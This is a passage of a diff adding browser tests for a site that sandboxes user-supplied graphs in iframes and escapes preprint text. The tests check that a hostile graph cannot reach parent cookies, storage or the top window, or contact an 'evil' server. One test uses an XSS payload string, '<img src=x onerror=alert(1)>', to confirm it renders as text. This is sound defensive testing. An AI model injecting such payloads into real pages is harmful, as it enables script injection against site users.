+    assert.ok(evilHits.includes("/control"), "the other server is reachable without the sandbox");
+    await page.goto(`${site}/probe/#g-hostile`);
+    const frame = await graph(page, "hostile");
+    assert.equal(await frame.locator("html").evaluate(() => origin), "null");
+    const url = page.url();
+    await frame.locator("#go").click();
+    const text = await until(() => frame.locator("#results").textContent(), Boolean, "the attempts");
+    const { control, ...results } = JSON.parse(text!);
+    assert.equal(control, "ran");
+    assert.equal(Object.keys(results).length, 16);
+    for (const [name, result] of Object.entries(results)) assert.match(result as string, /^blocked: /, name);
+    for (const name of ["parentDom", "parentCookie", "parentStorage", "ownCookie", "ownStorage", "topLocation", "topHref"]) assert.equal(results[name], "blocked: SecurityError", name);
+    await page.waitForTimeout(300);
+    assert.equal(page.url(), url);
+    assert.equal(tab.pages().length, 1);
+    assert.deepEqual(evilHits.filter((hit) => hit !== "/control"), []);
+    await tab.close();
+  });
+
+  test("a graph that navigates its own iframe is stopped before any request leaves", async () => {
+    const { page, context: tab } = await open("/probe/#g-runaway");
+    const frame = await graph(page, "runaway");
+    await frame.locator("#go").click();
+    await page.locator('#g-runaway [data-state="error"]').waitFor();
+    assert.match(await page.locator("#g-runaway .q-graph__status").innerText(), /tried to leave its sandbox/);
+    assert.equal(await page.locator("#g-runaway iframe").count(), 0);
+    assert.ok(!evilHits.some((hit) => hit.startsWith("/self")));
+    await tab.close();
+  });
+
+  test("a graph that throws says so, as text, and leaves the page working", async () => {
+    const { page, context: tab } = await open("/probe/#g-broken");
+    await graph(page, "broken", "error");
+    assert.equal(await page.locator("#g-broken .q-graph__status").innerText(), "This graph could not be drawn: <b>bad</b> data");
+    await graph(page, "probe");
+    await tab.close();
+  });
+
+  test("paper text is escaped, figures embed, and repeated headings keep their own anchors", async () => {
+    const { page, outside, errors, context: tab } = await open("/probe/");
+    assert.equal(await page.locator("#paper-title").innerText(), 'A <i>title</i> & "quotes"');
+    assert.equal(await page.locator("#preprint img").count(), 1);
+    assert.match(await page.locator("#preprint").innerText(), /<img src=x onerror=alert\(1\)>/);
+    await page.locator("#preprint img").scrollIntoViewIfNeeded();
+    await until(() => page.locator("#preprint img").evaluate((image: HTMLImageElement) => image.naturalWidth), (width) => width === 40, "the figure");
+    assert.equal(await page.locator("#s-synteny, #s-synteny-2").count(), 2);
+    assert.deepEqual(await page.locator(".q-toc__link").allTextContents(), ["Abstract", "Introduction", "Aim", "Synteny", "Synteny", "Figures", "Funding", "References"]);
+    assert.equal(await page.locator('link[rel="canonical"]').getAttribute("href"), "https://example.org/probe/");
+    assert.match((await page.locator("#prompt").textContent())!, /About A <i>title<\/i> & "quotes" \{\{unknown\}\}/);
+    assert.deepEqual(outside, []);
+    assert.deepEqual(errors, []);
+    await tab.close();
+  });
+});
